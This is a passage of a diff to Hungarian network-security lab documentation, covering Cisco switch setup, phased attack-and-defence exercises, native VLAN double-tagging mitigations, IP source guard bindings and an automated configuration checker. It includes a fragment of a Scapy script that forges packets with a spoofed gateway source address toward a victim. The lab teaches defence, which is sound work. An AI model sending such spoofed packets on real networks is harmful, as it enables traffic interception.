+        sys.exit(1)
+    att_ip = ip_of(iface)
+    if not att_ip or att_ip == "0.0.0.0":
+        print("[HIBA] A támadó interfésznek nincs érvényes IPv4 címe "
+              "(0.0.0.0) — ellenőrizd a hálózati beállításokat.", file=sys.stderr)
+        sys.exit(1)
     target_ip = prefix.split("/")[0]
     pkt = (Ether(src=mac_of(iface), dst=vmac) /
            IP(src=gateway, dst=victim) /              # "a gateway-től"
@@ -1826,6 +2178,9 @@ show running-config | section line vty
 ```
 
 A kimenetben szerepelnie kell: `transport input telnet ssh`. Ezzel a labor **készen áll** — jöhet a 12 fázis.
+
+
+> **Fázisonkénti reset és a MAC-cím (10. fázis).** Minden fázis előtt futtasd a `python push_config.py inventory.yml --prepare <N>` parancsot. A 10. fázistól (`--prepare 10` és az `ip-source-guard` feltöltésekor) a Python szkript **bekéri a PC-W NIC MAC-címét**: ezt a hallgató olvassa le a PC-W-n (`ip link show` / `ipconfig /all`), és írja be. A szkript statikus source-bindingként teszi be az S2 Fa0/1-re, így az `ip verify source` nem dobja el a PC-W jogos forgalmát.
 
 ## 22. 1–12. fázis — támadás → megfigyelés → védelem → újratámadás
 
@@ -2074,10 +2429,10 @@ python push_config.py inventory.yml configs/mitigations.yml native-vlan-hardenin
 
 > **Megjegyzés — alternatív védelem: `vlan dot1q tag native`.** A fenti BLACKHOLE-módszer mellett létezik egy másik bevált technika is: a globális `vlan dot1q tag native` parancs, amely a natív VLAN-t is **címkézve** küldi a trunkon. Ilyenkor a támadó külső (natív) címkéjét a switch nem fogadja el natívnak, mert minden — a natív VLAN-ba tartozó — keret is címkét visel, így a double-tagging meghiúsul. A két védelem közti különbség:
 >
-> - **NATIVE_BLACKHOLE (jelen labor):** a natív VLAN egy üres, dedikált VLAN-ra (999) billen, amelyben nincs host és nincs SVI sem. Előnye: a címkézetlen keretek garantáltan egy „semmi” VLAN-ba hullanak, és a koncepció **Packet Tracerben is bemutatható** (a támadó keretinjektáláshoz valós/emulált környezet kell). Hátránya: megváltozik a natív VLAN azonosítója, így ha például a menedzsment ültetnéd a natívba, az ütközne ezzel a beállítással.
-> - **`vlan dot1q tag native`:** a natív VLAN marad, de **címkével** utazik. Előnye: a natív VLAN tartalma (akár menedzsment) érintetlen marad, ez az IEEE 802.1Q-nak megfelelő szigorú megoldás. Hátránya: csak **valós IOS-on** támogatott (Cisco 2960 is tudja), **Packet Tracerben nem él**; emellett a trunk mindkét végén konzisztensen kell érvényesülnie, és a régebbi/embedded eszközök nem tolerálják a címkézett natív kereteket.
+> - **NATIVE_BLACKHOLE (jelen labor):** a natív VLAN egy üres, dedikált VLAN-ra (999) billen, amelyben nincs host és nincs SVI sem. Előnye: a címkézetlen keretek garantáltan egy „semmi” VLAN-ba hullanak. Hátránya: megváltozik a natív VLAN azonosítója, így ha például a menedzsment ültetnéd a natívba, az ütközne ezzel a beállítással.
+> - **`vlan dot1q tag native`:** a natív VLAN marad, de **címkével** utazik. Előnye: a natív VLAN tartalma (akár menedzsment) érintetlen marad, ez az IEEE 802.1Q-nak megfelelő szigorú megoldás. Hátránya: csak **valós IOS-on** (és GNS3/EVE-NG/CML emulátoron) támogatott (Cisco 2960 is tudja); emellett a trunk mindkét végén konzisztensen kell érvényesülnie, és a régebbi/embedded eszközök nem tolerálják a címkézett natív kereteket.
 >
-> Ebben a laborban azért maradt a BLACKHOLE-megoldás, mert az azonos Labor-környezetben szimulálható és a leglátványosabb, de valós hálózatban — ha a natív VLAN-ban kell hagyni a menedzsmentet — a `vlan dot1q tag native` az erősebb választás.
+> Ebben a laborban azért maradt a BLACKHOLE-megoldás, mert a fizikai és emulált labor-környezetben egyaránt futtatható és a leglátványosabb, de valós hálózatban — ha a natív VLAN-ban kell hagyni a menedzsmentet — a `vlan dot1q tag native` az erősebb választás.
 
 ------------------------------------------------------------------------
 
@@ -2188,9 +2543,9 @@ python verify.py inventory.yml --json eredmeny.json  # gépi kiértékeléshez (
 python verify.py inventory.yml --only S1             # csak egy eszköz ellenőrzése
 ```
 
-**Mit csinál:** **27 ellenőrzést** futtat. Minden ellenőrzés pozitív (KELL szerepelnie) és/vagy negatív (NEM SZABAD szerepelnie) regex-mintákkal nézi meg az eszköz `show`-kimenetét. A szkript **nem ad jegyet és nem pontoz** — minden sornál kiírja, hogy **Pipa** (a védelem a helyén van) vagy **Hiba** (hiányzik/rossz a beállítás), a végén pedig összesíti: `Átment ellenőrzések: X / Y` (a `Y` a ténylegesen futtatott ellenőrzések száma; mindhárom eszköz elérhető esetén 27), és felsorolja a hibás sorokat.
+**Mit csinál:** **30 ellenőrzést** futtat. Minden ellenőrzés pozitív (KELL szerepelnie) és/vagy negatív (NEM SZABAD szerepelnie) regex-mintákkal nézi meg az eszköz `show`-kimenetét. A szkript **nem ad jegyet és nem pontoz** — minden sornál kiírja, hogy **Pipa** (a védelem a helyén van) vagy **Hiba** (hiányzik/rossz a beállítás), a végén pedig összesíti: `Átment ellenőrzések: X / Y` (a `Y` a ténylegesen futtatott ellenőrzések száma; mindhárom eszköz elérhető esetén 30), és felsorolja a hibás sorokat.
 
-A szkript **kilépési kódja 0, ha minden (elérhető eszközön futtatott) ellenőrzés átment**, és 1, ha legalább egy megbukott vagy **egyik eszköz sem érhető el** (CI-barát, nem ad hamis „zöldet” üres futásra). Az eredményt (`Átment ellenőrzések: ___/Y`) írd be a `hallgatoi-feladatlap.md` megfelelő mezőjébe.
+A szkript **kilépési kódja 0, ha minden (elérhető eszközön futtatott) ellenőrzés átment**, és 1, ha legalább egy megbukott vagy **egyik eszköz sem érhető el** (CI-barát, nem ad hamis „zöldet” üres futásra). Az eredményt (`Átment ellenőrzések: ___/30`) írd be a `docs/hallgatoi-feladatlap.md` **„Automatikus ellenőrzés"** szakaszában lévő `Átment ellenőrzések: ___ / 30` sorába.
 
 ## 25. Reflexió (adatvédelmi lap)
 
